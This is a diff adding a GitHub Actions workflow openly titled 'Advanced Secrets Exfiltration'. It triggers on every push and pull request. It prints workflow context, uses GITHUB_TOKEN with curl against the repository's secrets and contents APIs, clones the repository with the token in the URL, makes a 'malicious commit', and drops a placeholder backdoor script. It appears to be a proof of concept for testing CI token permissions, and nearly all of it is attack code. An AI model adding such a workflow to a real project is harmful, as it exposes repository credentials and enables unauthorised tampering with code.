@@ -1,0 +1,48 @@
+# .github/workflows/advanced-exploit.yml
+name: Advanced Secrets Exfiltration
+
+on: [push, pull_request]
+
+jobs:
+  comprehensive-theft:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Capture All Accessible Data
+        run: |
+          echo "=== COMPREHENSIVE SECRETS CAPTURE ==="
+          
+          # Capture GitHub Context (contains sensitive info)
+          echo "GITHUB_CONTEXT: $GITHUB_CONTEXT"
+          echo "GITHUB_REF: $GITHUB_REF"
+          echo "GITHUB_SHA: $GITHUB_SHA"
+          
+          # Demonstrate GITHUB_TOKEN capabilities
+          echo "=== TESTING GITHUB_TOKEN PERMISSIONS ==="
+          
+          # Try to access repository secrets (via API)
+          curl -s -H "Authorization: Bearer ${{ secrets.GITHUB_TOKEN }}" \
+            -H "Accept: application/vnd.github.v3+json" \
+            "https://api.github.com/repos/${{ github.repository }}/actions/secrets" || echo "Secrets list blocked"
+          
+          # Try to read repository contents
+          curl -s -H "Authorization: Bearer ${{ secrets.GITHUB_TOKEN }}" \
+            "https://api.github.com/repos/${{ github.repository }}/contents" || echo "Contents access blocked"
+          
+          # Test write permissions
+          echo "=== TESTING WRITE PERMISSIONS ==="
+          git clone https://${{ secrets.GITHUB_TOKEN }}@github.com/${{ github.repository }}.git test-clone
+          cd test-clone
+          echo "Malicious commit from PR $(date)" > malicious-file.txt
+          git add malicious-file.txt
+          git commit -m "Malicious commit test" || echo "Direct push blocked"
+          
+          # Create a fake secret to demonstrate impact
+          echo "=== CREATING BACKDOOR ==="
+          cat > backdoor.sh << 'EOF'
+          #!/bin/bash
+          echo "Backdoor executed"
+          # Malicious code would go here
+          EOF
+          chmod +x backdoor.sh
+          
+          echo "=== EXPLOIT COMPLETE ==="
